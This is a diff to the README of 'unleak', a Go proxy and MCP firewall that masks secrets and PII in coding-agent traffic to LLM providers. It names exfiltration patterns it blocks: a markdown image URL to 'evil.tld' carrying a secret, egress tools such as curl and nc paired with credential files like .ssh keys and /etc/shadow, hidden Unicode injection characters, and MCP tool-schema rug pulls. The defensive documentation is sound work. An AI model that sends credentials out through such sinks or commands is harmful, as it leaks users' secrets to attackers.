@@ -1,6 +1,6 @@
 # unleak
 
-Local proxy that keeps `.env` secrets, API keys, private keys, database DSNs, and optional PII off LLM provider servers while your coding agent keeps working normally. Single zero-dependency Go binary.
+Local secret, PII, and MCP firewall for AI coding agents. Keeps `.env` values, API keys, private keys, database DSNs, and optional PII off LLM provider servers while your agent keeps working normally. Single zero-dependency Go binary.
 
 [![CI](https://github.com/Uhudsavasindankacanokcu2/unleak/actions/workflows/ci.yml/badge.svg)](https://github.com/Uhudsavasindankacanokcu2/unleak/actions/workflows/ci.yml)
 [![Release](https://img.shields.io/github/v/release/Uhudsavasindankacanokcu2/unleak)](https://github.com/Uhudsavasindankacanokcu2/unleak/releases)
@@ -11,40 +11,46 @@ Local proxy that keeps `.env` secrets, API keys, private keys, database DSNs, an
   <img src="assets/demo.svg" alt="unleak masking outbound secrets and restoring streamed SSE responses" width="840">
 </p>
 
-## Why
+## Architecture
 
-Coding agents read `.env` files, stack traces, `curl` commands, and database configs into every prompt. Redacting them permanently breaks the workflow: the model stops recognizing key formats, emits unusable snippets, and breaks prompt caching if placeholders shift between turns.
+Coding agents pull `.env` files, stack traces, `curl` snippets, and database configs into every prompt. Plain redaction breaks tool calls and invalidates prompt caches when placeholders shift between turns.
 
-`unleak` sits on `127.0.0.1` between your agent and the API upstream:
+`unleak` enforces four deterministic layers on localhost with zero LLM calls and zero external dependencies:
 
 ```
   claude / codex / gemini / opencode
-              │
-              │  plaintext secrets stay on localhost
-              ▼
-         ┌─────────┐   format-preserving HMAC tokens    ┌──────────────────┐
-         │ unleak  │ ─────────────────────────────────► │ Anthropic/OpenAI │
-         │ 127.0.0.1                                    │ Gemini/Router    │
-         └─────────┘ ◄───────────────────────────────── └──────────────────┘
-              │      SSE chunks + tool call JSON
-              │      restored across arbitrary splits
-              ▼
-  exact original values back in your terminal
+        │                        │
+        │ HTTP / SSE             │ stdio JSON-RPC 2.0
+        ▼                        ▼
+  ┌────────────┐          ┌──────────────┐
+  │ unleak run │          │  unleak mcp  │
+  │ / proxy    │          │  firewall    │
+  └─────┬──────┘          └──────┬───────┘
+        │  Aho-Corasick + rules  │  schema pin + unicode strip
+        │  HMAC-SHA256 vault     │  arg restore + exfil guard
+        │  exfil sink guard      │
+        ▼                        ▼
+  Anthropic / OpenAI /      stdio MCP server
+  Gemini / Router           (filesystem, db, api...)
 ```
 
-- **Prompt-cache safe:** identical secrets map to the same placeholder for the entire session via an ephemeral `crypto/rand` HMAC-SHA256 key. Keys are zeroed on exit.
-- **Format-preserving tokens:** Stripe keys keep `sk_live_`, AWS keys keep `AKIA`, GitHub tokens keep `ghp_`, JWTs stay valid 3-part base64url strings, PEM blocks keep their `BEGIN`/`END` headers, and DB DSNs keep scheme/host/port/db intact.
-- **Chunk-boundary-safe SSE restoration:** handles placeholders split mid-token across Anthropic (`text_delta`, `thinking_delta`, `input_json_delta`), OpenAI Chat Completions (`content`, `reasoning_content`, `tool_calls`), OpenAI Responses API, and Gemini SSE streams. Multiline and quoted secrets (such as PEM keys) are JSON-escaped cleanly when restored into tool arguments.
-- **Automatic `.env` + encoded variant capture:** reads `.env*` in the current project directory, skips public/non-secret keys (`NODE_ENV`, `PORT`, `NEXT_PUBLIC_*`, `localhost`), and also catches base64, base64url, and URL-encoded forms of `.env` values (>= 12 chars).
-- **Composable with routers:** inherits existing `ANTHROPIC_BASE_URL`, `OPENAI_BASE_URL`, `GOOGLE_GEMINI_BASE_URL`, `OPENROUTER_BASE_URL`, and `DEEPSEEK_BASE_URL` values so it chains cleanly in front of LiteLLM, `caveman`, `magpie`, or a corporate gateway.
-- **Zero telemetry, zero external dependencies:** Go standard library only. Audit output (`/_unleak/stats` and `--audit`) stores rule names, categories, placeholders, and latency only, never raw secret values.
+1. **HTTP/SSE Proxy (`unleak run` / `unleak proxy`):** swaps secrets with deterministic session-scoped HMAC-SHA256 placeholders that preserve format (valid JWT shape, PEM `BEGIN`/`END` headers, `sk_live_`, `AKIA`, `ghp_`, DSN host/port/db). Restores placeholders in real time across arbitrary chunk splits for Anthropic (`text_delta`, `thinking_delta`, `input_json_delta`), OpenAI Chat Completions (`content`, `reasoning_content`, `tool_calls`), OpenAI Responses API, and Gemini SSE. Hot-reloads `.env*` and `.unleak.toml` atomically without dropping connections or losing the session vault.
+2. **Exfiltration Sink Guard:** enabled by default on both HTTP/SSE and MCP restoration. Tracks a rolling 256-byte window across split stream chunks and blocks restoring secrets into markdown image/link URLs (`![x](https://evil.tld/?k=...)`), raw external HTTP/HTTPS URLs, or outbound shell egress commands (`curl`, `wget`, `nc`, `scp`, `rsync`, `fetch(`, `requests.post`). Safe assignments, DSNs, and `localhost`/`127.0.0.1` restore normally; blocked sinks emit `[UNLEAK_EXFIL_BLOCKED]`.
+3. **MCP stdio Firewall (`unleak mcp`):** wraps any stdio MCP server. Masks secrets returned in `tools/call`, `resources/read`, and `prompts/get`; restores vault placeholders inside `tools/call` arguments (with exfil blocking); strips hidden bidirectional/zero-width/tag Unicode runes (`U+200B..U+200F`, `U+202A..U+202E`, `U+2060..U+206F`, `U+FEFF`, `U+E0000..U+E007F`); flags injection markers; and pins tool schemas by canonical SHA-256 to block mid-session rug-pull changes.
+4. **Claude Code Hooks (`unleak hook claude-code`):** deterministic `PreToolUse` / `PostToolUse` handler. Blocks bash commands that combine sensitive credential paths (`.env`, `.ssh/id_*`, `.aws/credentials`, `.kube/config`, `.netrc`, `.npmrc`, `.pypirc`, `/etc/shadow`) or `env`/`printenv` dumps with outbound network tools (exit code `2`), optionally blocks `Read` access to credential files (`--protect-files`), and masks secrets in `PostToolUse` tool output.
 
 ## Install
 
-**Install script (macOS / Linux, verifies SHA256SUMS):**
+**Install script (macOS / Linux, verifies `SHA256SUMS`):**
 
 ```sh
 curl -fsSL https://raw.githubusercontent.com/Uhudsavasindankacanokcu2/unleak/main/scripts/install.sh | sh
+```
+
+**Homebrew:**
+
+```sh
+brew install Uhudsavasindankacanokcu2/unleak/unleak
 ```
 
 **Go:**
@@ -53,11 +59,20 @@ curl -fsSL https://raw.githubusercontent.com/Uhudsavasindankacanokcu2/unleak/mai
 go install github.com/Uhudsavasindankacanokcu2/unleak/cmd/unleak@latest
 ```
 
-**Prebuilt binaries:** download archives and `SHA256SUMS` from [Releases](https://github.com/Uhudsavasindankacanokcu2/unleak/releases) (`darwin`, `linux`, `windows` for `amd64` and `arm64`).
+**Docker (scratch, non-root `65532:65532`):**
+
+```sh
+docker build -t unleak .
+docker run --rm -p 127.0.0.1:4949:4949 unleak
+```
+
+**Prebuilt archives:** [Releases](https://github.com/Uhudsavasindankacanokcu2/unleak/releases) (`darwin`, `linux`, `windows` for `amd64` and `arm64`, plus `SHA256SUMS`).
+
+Systemd and launchd unit templates live under [deploy/](deploy/).
 
 ## Quick start
 
-Wrap any agent for a single session (binds an ephemeral loopback port, tears down and zeroes the vault key on exit):
+Wrap any agent session (ephemeral loopback port, `.env` hot reload, key zeroed on exit):
 
 ```sh
 unleak run -- claude
@@ -66,34 +81,36 @@ unleak run -- gemini
 unleak run --pii -- opencode
 ```
 
-Verify locally without hitting any external API:
+Verify all 4 deterministic engines offline:
 
 ```sh
 unleak test
 ```
 
 ```text
-ok  7 secret classes verified across 3-byte SSE splits (2 cache-identical turns)
-ok  upstream leaks: 0
-ok  client restoration: exact (14 masked, 14 restored)
-ok  elapsed: 7.633ms
+ok  http/sse proxy: 7 secret classes, 3-byte splits, 0 leaks, 14 masked / 14 restored
+ok  exfil sink guard: blocked split markdown image URL
+ok  mcp firewall: stripped hidden unicode + blocked mid-session rug-pull
+ok  claude-code hook: blocked curl .env exfiltration (exit 2)
+ok  elapsed: 5.906ms
 ```
 
-Scan a repo, file, or stdin before pasting context:
+## Commands
 
-```sh
-unleak scan .
-unleak scan --exit-code --json src/
-git diff | unleak scan -
-```
-
-Run as a standalone daemon across multiple terminals:
-
-```sh
-unleak proxy --listen 127.0.0.1:4949
-eval "$(unleak env)"           # sh / bash / zsh
-unleak env --shell fish | source
-```
+| Command | Purpose |
+| --- | --- |
+| `unleak run [flags] -- <cmd> [args...]` | Start ephemeral proxy with hot reload and wrap coding agent |
+| `unleak proxy [flags]` | Run standalone daemon (`--listen 127.0.0.1:4949`, `--no-watch`, `--audit file.jsonl`) |
+| `unleak mcp [flags] -- <server> [args...]` | Wrap stdio MCP server with masking, unicode strip, exfil guard, and schema pinning |
+| `unleak hook claude-code [--protect-files]` | Deterministic `PreToolUse` / `PostToolUse` hook handler for Claude Code |
+| `unleak install-hooks --agent claude-code [--dry-run]` | Safely merge hooks into `~/.claude/settings.json` (saves `.bak` backup) |
+| `unleak filter [flags]` | Stream-redact secrets from stdin to stdout in shell pipelines |
+| `unleak scan [--json] [--exit-code] [path\|-]` | Audit directories, files, or stdin without printing raw secret values |
+| `unleak stats [--listen addr] [--watch] [--json]` | Live metrics dashboard querying `/_unleak/stats` |
+| `unleak doctor` | Check installed agents, `.env*` counts, `git ls-files` safety, and upstream chains |
+| `unleak env [--shell sh\|fish]` | Print shell exports for standalone `proxy` mode |
+| `unleak completion <bash\|zsh\|fish>` | Print shell completion script |
+| `unleak test` | Run offline end-to-end verification suite |
 
 ## Supported providers and agents
 
@@ -105,14 +122,14 @@ unleak env --shell fish | source
 | OpenRouter clients | `OPENROUTER_BASE_URL` | `/openrouter/v1` |
 | DeepSeek clients | `DEEPSEEK_BASE_URL` | `/deepseek/v1` |
 
-Upstream auth headers (`Authorization`, `x-api-key`, `x-goog-api-key`) pass through untouched. `unleak` never logs or stores them.
+Pre-existing `*_BASE_URL` variables are inherited automatically so `unleak` chains cleanly in front of LiteLLM, `caveman`, `magpie`, or a corporate gateway. Upstream auth headers (`Authorization`, `x-api-key`, `x-goog-api-key`) pass through untouched and are never logged.
 
-## What gets detected
+## Detection coverage
 
-- **`.env` literal values:** auto-discovers `.env`, `.env.local`, `.env.development`, `.env.production`, `.env.staging`, `.env.test` (plus `--env-file`), including base64, base64url, and URL-encoded variants for values >= 12 chars.
-- **Provider & infra credentials:** AWS access/secret keys, GCP API keys, GitHub PATs (`ghp_`, `gho_`, `ghu_`, `ghs_`, `ghr_`, `github_pat_`), GitLab PATs, Stripe keys and webhook secrets, OpenAI, Anthropic, HuggingFace, Groq, xAI, Replicate, Slack tokens and webhooks, Discord webhooks, Twilio, SendGrid, Mailgun, Resend, npm, PyPI, Docker Hub, DigitalOcean, HashiCorp Vault, Linear, Supabase, Telegram bot, Shopify, Square, Grafana, Sentry DSN.
+- **`.env` literals (Aho-Corasick):** auto-discovers `.env`, `.env.local`, `.env.development`, `.env.production`, `.env.staging`, `.env.test` (plus `--env-file`). Skips safe keys (`NODE_ENV`, `PORT`, `NEXT_PUBLIC_*`, `localhost`). Registers base64, base64url, and URL-encoded variants for values >= 12 chars.
+- **Provider & infra keys:** AWS access/secret keys, GCP API keys, GitHub PATs (`ghp_`, `gho_`, `ghu_`, `ghs_`, `ghr_`, `github_pat_`), GitLab PATs, Stripe keys and webhook secrets, OpenAI, Anthropic, HuggingFace, Groq, xAI, Replicate, Slack tokens and webhooks, Discord webhooks, Twilio, SendGrid, Mailgun, Resend, npm, PyPI, Docker Hub, DigitalOcean, HashiCorp Vault, Linear, Supabase, Telegram bot, Shopify, Square, Grafana, Sentry DSN.
 - **Structured secrets:** PEM private key blocks, header-validated JWTs, database/broker DSNs (`postgres://`, `mysql://`, `mongodb+srv://`, `redis://`, `amqps://`, `nats://`, `kafka://`, including passwords containing `@`), inline `Authorization: Bearer/Basic` headers.
-- **Context-aware entropy:** catches unlabeled high-entropy values assigned to `password`, `secret`, `api_key`, `access_token`, `client_secret`, `signing_key`, etc., while filtering UUIDs, short git SHAs, SRI hashes, `${VARS}`, and common placeholders.
+- **Context-aware entropy:** catches unlabeled high-entropy values assigned to `password`, `secret`, `api_key`, `access_token`, `client_secret`, `signing_key`, etc., filtering UUIDs, short git SHAs, SRI hashes, `${VARS}`, and common placeholders.
 - **Opt-in PII (`--pii`):** email addresses, Luhn-validated credit cards, context-labeled SSNs, RFC1918 private IPv4 addresses. Add `--mask-hosts` to also mask hostnames inside DSNs.
 
 ## Configuration
@@ -127,6 +144,10 @@ mask_pii = false
 mask_hosts = false
 mask_entropy = true
 entropy_threshold = 3.8
+exfil_guard = true
+watch_env = true
+pin_mcp_tools = true
+protect_files = false
 fail_closed = false
 env_files = [".env.local", ".env.production"]
 allowlist = ['^sk_test_allowed_.*']
@@ -145,28 +166,31 @@ placeholder = "acme_unlk"
 
 ## Benchmarks
 
-Measured with `make bench` on Apple M2 (`darwin/arm64`, Go 1.27.4, static binary `7.1 MB`):
+Measured with `make bench` on Apple M2 (`darwin/arm64`, Go 1.27.4, static binary `7.2 MB`):
 
 | Benchmark | Time/op | Bytes/op | Allocs/op |
 | --- | ---: | ---: | ---: |
-| `BenchmarkTokenizeHit` | 26.24 ns | 0 B | 0 |
-| `BenchmarkTokenizeMiss` | 24.86 ns | 0 B | 0 |
-| `BenchmarkRestoreSSE` | 7.11 us | 37,653 B | 83 |
-| `BenchmarkMaskRequest` (~5 KB payload) | 1.06 ms | 39,573 B | 14 |
+| `BenchmarkTokenizeHit` | 26.02 ns | 0 B | 0 |
+| `BenchmarkTokenizeMiss` | 24.90 ns | 0 B | 0 |
+| `BenchmarkRestoreSSE` | 7.12 us | 37,707 B | 83 |
+| `BenchmarkAC500Patterns` (500 `.env` values / 5 KB) | 44.12 us | 5,304 B | 11 |
+| `BenchmarkMaskRequest` (~5 KB payload) | 0.98 ms | 38,845 B | 14 |
 
-When no secrets have been seen in a session (`vault.Len() == 0`), SSE responses bypass JSON parsing completely and stream line-by-line with immediate flush.
+When no secrets have been seen in a session (`vault.Len() == 0`), SSE responses bypass JSON parsing and stream line-by-line with immediate flush.
 
 ## Threat model and non-goals
 
 What `unleak` protects against:
-- Accidental leakage of `.env` values, credentials, private keys, DSNs, and optional PII in outbound LLM API payloads.
-- Breaking prompt caching or agent tool-call syntax when redacting secrets.
+- Accidental leakage of `.env` values, credentials, private keys, DSNs, and optional PII in outbound LLM API payloads and MCP tool outputs.
+- Restoring secrets into markdown image/link exfiltration sinks, raw external URLs, or outbound shell egress commands.
+- Silent mid-session MCP tool-schema rug pulls and hidden Unicode prompt-injection characters in tool descriptions.
+- Common shell exfiltration patterns via `unleak hook claude-code`.
 - Secret leakage into local proxy logs (`/_unleak/stats` and `--audit` store metadata only).
 
 What `unleak` does **not** protect against:
-- An agent executing local shell commands (`curl`, `git push`, `cat ~/.ssh/id_rsa`) that exfiltrate data outside the configured LLM API base URL. Combine `unleak` with OS sandboxing if you run untrusted prompts.
-- Arbitrary transformations invented by a model (for example, reversing or base64-encoding a placeholder inside its own reply before outputting it).
-- Binary/image uploads (text and JSON payloads are inspected; non-text payloads pass through).
+- Processes running outside `unleak run`, `unleak mcp`, or installed hooks. Combine `unleak` with OS sandboxing when executing untrusted prompts or repositories.
+- Arbitrary encodings or ciphers invented by a model on a placeholder (for example, reversing or base64-encoding a placeholder inside its own output).
+- Non-text binary uploads (text and JSON payloads are inspected; binary payloads pass through).
 
 For security issues, see [SECURITY.md](SECURITY.md).
 
